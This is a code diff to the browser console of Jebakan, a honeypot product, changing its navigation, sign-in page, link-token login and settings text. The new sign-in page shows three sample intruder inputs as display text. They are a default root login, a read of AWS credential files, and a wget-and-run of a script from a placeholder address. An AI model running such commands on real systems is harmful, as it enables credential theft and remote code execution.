@@ -51,24 +51,45 @@ const row = (href, ...c) => h("tr", {class: "go", tabindex: 0, onclick: e => { i
 const opt = (v, label, cur) => h("option", {value: v, selected: v === cur}, label);
 
 /* ---- frame ---- */
+const ICONS = {
+  overview: "M4 20V4M4 20h16M8 16v-4M12 16V8M16 16v-6M20 16V6", sessions: "M4 5h16a1 1 0 0 1 1 1v12a1 1 0 0 1-1 1H4a1 1 0 0 1-1-1V6a1 1 0 0 1 1-1zM7 9l3 3-3 3M13 15h4",
+  events: "M8 6h13M8 12h13M8 18h13M3.5 6h.01M3.5 12h.01M3.5 18h.01", files: "M6 3h8l5 5v12a1 1 0 0 1-1 1H6a1 1 0 0 1-1-1V4a1 1 0 0 1 1-1zM14 3v5h5",
+  services: "M4 4h16v7H4zM4 13h16v7H4zM8 7.5h.01M8 16.5h.01", deception: "M12 3 4 6v6c0 5 3.4 8.3 8 9 4.6-.7 8-4 8-9V6l-8-3zM9 12l2 2 4-4",
+  settings: "M4 7h9M17 7h3M4 17h3M11 17h9M15 9a2 2 0 1 0 0-4 2 2 0 0 0 0 4zM9 19a2 2 0 1 0 0-4 2 2 0 0 0 0 4z", out: "M15 4h3a2 2 0 0 1 2 2v12a2 2 0 0 1-2 2h-3M10 17l-5-5 5-5M5 12h11"};
+const icon = n => svg("svg", {class: "i", viewBox: "0 0 24 24", "aria-hidden": "true"}, svg("path", {d: ICONS[n]}));
+const emblem = () => h("span", {class: "tile"}, h("img", {src: "/img/emblem.png", alt: "", width: 133, height: 130}));
 const PAGES = [["overview", "Overview"], ["sessions", "Sessions"], ["events", "Events"], ["files", "Captured files"], ["services", "Services"], ["deception", "Deception"], ["settings", "Settings"]];
 function frame(page, ...body) {
-  const nav = h("nav", {"aria-label": "Main"}, h("b", null, "Jebakan"), h("span", {class: "host"}, frame.host || ""),
-    PAGES.map(([id, l]) => h("a", {href: "#/" + id, "aria-current": id === page ? "page" : null}, l)),
-    h("button", {class: "sm", onclick: act(async () => { await api("logout", "POST"); signIn(); })}, "Sign out"));
+  const nav = h("nav", {"aria-label": "Main"}, h("a", {class: "brand", href: "#/overview", "aria-label": "Jebakan by Red Cell Security"}, emblem(), h("span", {class: "mark"}, "Jebakan")), h("span", {class: "host"}, frame.host || ""),
+    PAGES.map(([id, l]) => h("a", {class: "to", href: "#/" + id, "aria-current": id === page ? "page" : null}, icon(id), l)),
+    h("button", {onclick: act(async () => { await api("logout", "POST"); signIn(); })}, icon("out"), "Sign out"));
   app.replaceChildren(h("div", {class: "shell"}, nav, h("main", null, body)));
 }
-async function signIn() {
+// What an intruder types and what the operator gets for it. Fixed text.
+const SCENE = [["root / toor", "The login is accepted and recorded"], ["cat /root/.aws/credentials", "The keys are planted. Using them raises an alert"], ["wget http://203.0.113.9/x.sh; sh x.sh", "The file is stored for analysis and never runs"]];
+async function signIn(problem) {
   clearTimeout(timer); const my = ++gen; dirty = false;
   const {method} = await api("login").catch(() => ({})); if (my !== gen) return;
-  const word = method === "password" ? "Password" : "Access token";
-  const p = h("input", {id: "p", type: "password", autocomplete: "current-password"}), err = h("p", {class: "hot", role: "alert"});
-  app.replaceChildren(h("form", {class: "signin", onsubmit: async e => { e.preventDefault(); err.textContent = ""; try { await api("login", "POST", {secret: p.value}); route(); } catch (x) { err.textContent = x.message; p.select(); } }},
-    h("h1", null, "Jebakan"), h("label", {for: "p"}, word), p, err, h("button", {class: "pri"}, "Sign in")));
+  const pw = method === "password";
+  const p = h("input", {id: "p", type: "password", autocomplete: "current-password"}), err = h("p", {class: "hot", role: "alert"}, problem || "");
+  app.replaceChildren(h("div", {class: "auth"},
+    h("main", {class: "enter"}, h("img", {class: "logo", src: "/img/logo.png", alt: "Red Cell", width: 480, height: 844}), h("h1", {class: "mark"}, "Jebakan"), h("p", {class: "tag"}, "Honeypot by Red Cell Security"),
+      h("form", {class: "signin", onsubmit: async e => { e.preventDefault(); err.textContent = ""; try { await api("login", "POST", {secret: pw ? p.value : p.value.split("#token=").pop()}); route(); } catch (x) { err.textContent = x.message; p.select(); } }},
+        h("label", {for: "p"}, pw ? "Password" : "Access token"), p, err, h("button", {class: "pri"}, "Sign in"),
+        h("p", {class: "hint"}, pw ? "Forgot it? Run jebakan.py --new-token on the honeypot." : "Open the link Jebakan printed when it started, or paste it here. Each restart prints a new one."))),
+    h("aside", {class: "scene", "aria-hidden": "true"}, h("h2", null, "Let them in. See everything they do."), h("ol", null, SCENE.map(([c, t]) => h("li", null, h("code", null, c), h("span", null, t)))))));
   p.focus();
+}
+// The link printed at startup is /#token=... A fragment is never sent to a server, and it is dropped from the address bar and history here.
+async function useLink() {
+  const secret = location.hash.slice(7);
+  history.replaceState(null, "", location.pathname + "#/overview"); at_ = location.hash;
+  try { await api("login", "POST", {secret}); } catch (e) { signIn(e.message); return false; }
+  return true;
 }
 async function route() {
   clearTimeout(timer); dirty = false;
+  if (location.hash.startsWith("#token=") && !await useLink()) return;
   const my = ++gen, [path, qs] = (location.hash.slice(2) || "overview").split("?"), parts = path.split("/").map(decodeURIComponent), q = new URLSearchParams(qs || "");
   const v = {overview, sessions, events, files, services, deception, settings}[parts[0]] || overview;
   const draw = async first => {
@@ -95,12 +116,13 @@ async function overview(p, q, ok) {
   const run = (n, a) => act(async () => { try { await api("services/" + n + "/" + a, "POST"); } finally { if (ok()) await overview(p, q, ok); } }, NAMES[n] + (a === "stop" ? " stopped" : " started"));
   const fact = (n, l) => h("div", null, h("dt", null, l), h("dd", null, n.toLocaleString()));
   const bad = Object.entries(st.delivery), y = scrollY;
-  frame("overview", h("div", {class: "top"}, h("h1", null, "Last 24 hours")),
+  const up = st.services.filter(s => s.running).length;
+  frame("overview", h("div", {class: "hero"}, h("div", {class: "who"}, emblem(), h("div", null, h("h1", null, st.hostname), h("p", null, up + " of " + st.services.length + " services listening"))),
+      h("dl", {class: "facts", "aria-label": "Last 24 hours"}, fact(o.totals.sources, "sources"), fact(o.totals.sessions, "sessions"), fact(o.totals.logins, "successful logins"), fact(o.totals.payloads, "files captured"))),
     st.central.enrolled && (st.central.revoked || st.central.error) ? h("p", {class: "note"}, "Central server: " + st.central.error) : null,
     bad.map(([k, v]) => h("p", {class: "note"}, "Not delivering to " + k + ": " + v)),
     st.dropped ? h("p", {class: "note"}, st.dropped + " events were dropped because they arrived faster than the disk could store them.") : null,
-    h("dl", {class: "facts"}, fact(o.totals.sources, "sources"), fact(o.totals.sessions, "sessions"), fact(o.totals.logins, "successful logins"), fact(o.totals.payloads, "files captured")),
-    h("section", null, h("div", {class: "board"}, st.services.map(s => h("div", {class: "port" + (s.running ? "" : " off")},
+    h("section", null, h("h2", null, "Last 24 hours"), h("div", {class: "board"}, st.services.map(s => h("div", {class: "port" + (s.running ? "" : " off")},
       h("span", {class: "n"}, s.port), h("a", {class: "name", href: "#/services/" + s.name}, NAMES[s.name]), strip(o.strip[s.name]),
       h("span", {class: "st"}, s.running ? s.live ? h("span", {class: "live"}, s.live + " connected now") : "Listening" : h("span", {class: "dim"}, "Stopped")),
       h("span", {class: "acts"}, s.running ? h("button", {class: "sm", onclick: run(s.name, "stop")}, "Stop") : h("button", {class: "sm", onclick: run(s.name, "start")}, "Start")),
@@ -279,9 +301,9 @@ async function settings(p, q, ok) {
     await api("access/password", "POST", {secret: cur.value, new: n1.value}); route(); toast("Password set. Sign in with it from now on.");
   });
   const useToken = act(async () => {
-    if (!confirm("Create a new access token? Your current " + kind + " stops working and other browsers are signed out.")) return;
+    if (!confirm("Create a new sign-in link? Your current " + kind + " stops working and other browsers are signed out.")) return;
     const r = await api("access/token", "POST", {secret: cur.value}); cur.value = "";
-    fresh.replaceChildren(h("p", null, "New access token ", h("code", null, r.token)), h("p", {class: "dim"}, "Save it now. It is shown once."));
+    fresh.replaceChildren(h("p", null, "New link ", h("code", null, location.origin + "/#token=" + r.token)), h("p", {class: "dim"}, "It works until Jebakan restarts."));
   });
   const cs = s === "central" ? (await api("state")).central : null; if (!ok()) return;
   const tok = h("textarea", {id: "tok", rows: 4, spellcheck: "false", placeholder: "jebakan1."});
@@ -295,8 +317,8 @@ async function settings(p, q, ok) {
       h("div", {class: "f"}, h("label", {for: "tok"}, "Enrollment token"), h("div", null, tok, h("div", {class: "help"}, "Works once. Only events from now on are sent."))), h("div", {class: "bar"}, h("button", {class: "pri"}, "Connect")));
   const test = ch => h("button", {type: "button", onclick: act(() => api("testalert", "POST", {channel: ch}), "Test alert sent")}, "Test " + ch);
   frame("settings", h("div", {class: "top"}, h("h1", null, "Settings")), h("div", {class: "split"}, h("div", {class: "side"}, T.map(([k, l]) => h("a", {href: "#/settings/" + k, "aria-current": k === s ? "true" : null}, l))),
-    s === "central" ? central() : s === "console" ? h("div", null, h("div", {class: "form"}, h("p", null, "You sign in with " + (kind === "password" ? "a password." : "an access token. You can use a password instead.")), curRow, n1Row, n2Row,
-        h("div", {class: "bar"}, h("button", {class: "pri", onclick: usePassword}, kind === "password" ? "Change password" : "Use a password"), h("button", {onclick: useToken}, kind === "password" ? "Use an access token instead" : "New access token")), fresh),
+    s === "central" ? central() : s === "console" ? h("div", null, h("div", {class: "form"}, h("p", null, kind === "password" ? "You sign in with a password." : "You sign in with the link Jebakan prints when it starts. Each restart makes a new one. Set a password if you want a sign-in that stays the same."), kind === "password" ? curRow : null, n1Row, n2Row,
+        h("div", {class: "bar"}, h("button", {class: "pri", onclick: usePassword}, kind === "password" ? "Change password" : "Use a password"), h("button", {onclick: useToken}, kind === "password" ? "Use a sign-in link instead" : "New sign-in link")), fresh),
       h("p", null, "Version ", h("code", null, c.version), "."), h("p", null, "This console listens on ", h("code", null, w.bind_ip + ":" + w.port), "."), h("p", {class: "dim"}, "Change that from the command line with ", h("code", null, "--web-bind"), " and ", h("code", null, "--web-port"), "."))
       : form(c.sections[s], c.config[s], v => api("section/" + s, "PUT", v).then(() => { }), s === "network" ? "Saving restarts running services." : s === "alerts" ? "Save before testing." : "", s === "alerts" ? [test("webhook"), test("email")] : null)));
 }
